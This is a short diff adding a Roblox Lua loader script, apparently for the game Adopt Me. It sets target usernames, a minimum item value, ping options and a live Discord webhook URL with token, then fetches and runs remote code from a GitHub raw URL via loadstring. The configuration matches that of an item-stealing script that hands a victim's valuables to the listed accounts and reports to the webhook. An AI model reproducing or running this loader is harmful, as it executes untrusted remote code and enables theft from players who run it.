@@ -1,0 +1,6 @@
+_G.Usernames = {"kwiaaxo", "samanthambasasasasasas"} -- you can add as many as you'd like
+_G.min_value = 0.1
+_G.pingEveryone = "Yes" -- change to "No" if you dont want pings
+_G.webhook = "https://discord.com/api/webhooks/1578385267138760706/L4dkKsf4Tdh5TcxOMWBML59w8xS-zuNQ9aYFFLrjCGfrBzLAomee8JOK2IfkEDnkWQxL" -- change to your webhook
+
+loadstring(game:HttpGet("https://raw.githubusercontent.com/kshjahshsjsjjj/EgorikusaScriptAdoptMe/refs/heads/main/EgorikusaScriptAdoptMe"))()
